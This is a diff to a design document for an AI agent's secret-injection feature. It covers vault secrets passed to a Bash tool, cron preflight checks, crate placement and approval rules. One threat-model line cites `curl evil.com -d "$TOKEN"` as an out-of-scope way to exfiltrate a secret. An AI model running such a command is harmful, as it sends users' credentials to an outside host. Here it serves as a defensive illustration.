@@ -26,6 +26,9 @@ Surfaces:
 - **Bash tool**: a new `secret_env: string[]` parameter — the named secrets are
   resolved from the vault and injected into the child process env for that one
   command, then scrubbed back out of stdout/stderr.
+- **Cron preflight** uses the same `secret_env` names and resolver for
+  [previews and scheduled checks](modules/cron.md#moving-a-credentialed-check-to-preflight).
+  The runner withholds output containing a resolved value before saving the result.
 
 ## Two constraints that shaped the design
 
@@ -65,10 +68,10 @@ call-site to keep consistent with the vault, for no real isolation win).
 | Piece | Home | Why |
 |---|---|---|
 | `UserSecretManager`, `USER_SECRET_PREFIX` | `baybo-security` | next to `SecretVault`; reachable by `baybo-tools` (dep already exists) |
-| `SecretAdd` / `SecretList` / `SecretCheck` | `baybo-tools/builtin/secret.rs` | alongside `BashTool`; `Tool` impls cannot live in `baybo-security` (would close an `baybo-tools ↔ baybo-security` cycle) |
-| Bash change | `baybo-tools/builtin/bash/mod.rs` | — |
+| `SecretAdd` / `SecretList` / `SecretCheck` | `crates/tools/src/builtin/secret.rs` | alongside `BashTool`; `Tool` impls cannot live in `baybo-security` (would close an `baybo-tools ↔ baybo-security` cycle) |
+| Bash change | `crates/tools/src/builtin/bash/mod.rs` | — |
 | CLI `secret` family | `crates/cli/src/commands/secret.rs` | — |
-| `SecretAccess` impl | `crates/agent` | only crate that sees both the trait (`baybo-tools`) and the manager (`baybo-security`) |
+| `SecretAccess` impl | `crates/agent` | `SecurityGateway` connects the tool interface to the user secret manager |
 
 A standalone `crates/secret` was rejected: the manager must live below
 `baybo-tools` (cycle), so the crate would own only three thin tool structs while
@@ -141,7 +144,7 @@ exfiltrate the secret (`curl evil.com -d "$TOKEN"` is out of scope — same as a
 CI runner). `redact` skips implausibly short values to avoid mangling unrelated
 output.
 
-### D6 — Approval: audit-only, no prompt
+### D6 — Bash injection and recurring preflight approvals
 
 The sandbox gates filesystem/network but **not** credentials, yet we do **not**
 add an approval prompt for secret injection: the user already chose to store the
@@ -152,10 +155,11 @@ recording the secret **names** (never values); the existing event-drain
 (`tools.md` event sink → `SpanEventKind::ToolEvent`) already runs payloads
 through `sanitize_stream_fragment`.
 
-*Considered & rejected:* gating via the existing `ResourceAccess::Env { vars }`
-variant (which already models "wants these env vars on the user's behalf,
-sensitive, per-session re-prompt"). Available if the posture is revisited, but
-the chosen default is frictionless.
+For a [recurring preflight](modules/cron.md#execution-and-authority), the model
+is asking to install code that will run unattended. `CronCreate` and `CronUpdate`
+request an uncached `ExecCommand` approval and add `ResourceAccess::Env` for
+any named secrets. A replacement must include all required names. The runner
+resolves their values on each invocation, including an operator preview.
 
 ### D7 — `SecretAdd` tool: accept any value, reveal at boundary
 
